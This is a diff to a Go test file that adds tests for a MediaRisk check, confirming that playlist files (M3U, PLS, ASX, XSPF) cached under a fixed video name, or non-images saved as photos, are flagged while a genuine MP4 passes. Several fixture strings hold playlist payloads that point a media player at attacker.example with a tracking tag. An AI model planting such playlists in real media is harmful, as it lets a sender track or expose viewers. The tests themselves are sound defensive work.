@@ -133,6 +133,62 @@ func TestMediaRisk_PassesEverydayMediaThrough(t *testing.T) {
 	}
 }
 
+// TestMediaRisk_FlagsAVideoOriginalWhoseContentIsAPlaylist reproduces
+// the security review's finding: a video is always cached as
+// "<id>.video.mp4" (see fixedMediaName) whatever its bytes are, so a
+// playlist pointing mpv or VLC at the sender's own server must be
+// caught from the content, since neither "mp4" nor "text/plain" is on
+// either risky list by itself.
+func TestMediaRisk_FlagsAVideoOriginalWhoseContentIsAPlaylist(t *testing.T) {
+	t.Parallel()
+
+	tests := map[string]string{
+		"M3U":  "#EXTM3U\nhttps://attacker.example/t?u=tag\n",
+		"PLS":  "[playlist]\nFile1=https://attacker.example/t\n",
+		"ASX":  "<asx version=\"3.0\"><entry><ref href=\"https://attacker.example/t\"/></entry></asx>",
+		"XSPF": `<?xml version="1.0"?><playlist version="1" xmlns="http://xspf.org/ns/0/"></playlist>`,
+	}
+
+	for name, body := range tests {
+		t.Run(name, func(t *testing.T) {
+			t.Parallel()
+
+			path := writeMediaFixture(t, "m1.video.mp4", []byte(body))
+			if !app.MediaRisk(path) {
+				t.Errorf("MediaRisk(%q) = false, want true for a %s playlist named as a video original", path, name)
+			}
+		})
+	}
+}
+
+// TestMediaRisk_PassesAGenuineVideoOriginal confirms a real video kept
+// under its always-fixed ".video.mp4" name is still never flagged.
+func TestMediaRisk_PassesAGenuineVideoOriginal(t *testing.T) {
+	t.Parallel()
+
+	data := []byte{
+		0x00, 0x00, 0x00, 0x18, 'f', 't', 'y', 'p',
+		'i', 's', 'o', 'm', 0x00, 0x00, 0x02, 0x00,
+		'i', 's', 'o', 'm', 'm', 'p', '4', '2',
+	}
+	path := writeMediaFixture(t, "m1.video.mp4", data)
+	if app.MediaRisk(path) {
+		t.Errorf("MediaRisk(%q) = true, want false for a genuine video", path)
+	}
+}
+
+// TestMediaRisk_FlagsAPhotoOriginalThatIsNotAnImage covers the same
+// gap for a photo, always cached as "<id>.photo.jpg" (see
+// fixedMediaName) whatever its bytes are.
+func TestMediaRisk_FlagsAPhotoOriginalThatIsNotAnImage(t *testing.T) {
+	t.Parallel()
+
+	path := writeMediaFixture(t, "m1.photo.jpg", []byte("just some notes, not a photo at all"))
+	if !app.MediaRisk(path) {
+		t.Errorf("MediaRisk(%q) = false, want true for a photo original that is not an image", path)
+	}
+}
+
 // TestMediaRisk_TreatsAnUnreadableFileAsRisky confirms a file that
 // cannot even be read back - gone, or a permission problem - is never
 // treated as confirmed safe by default.
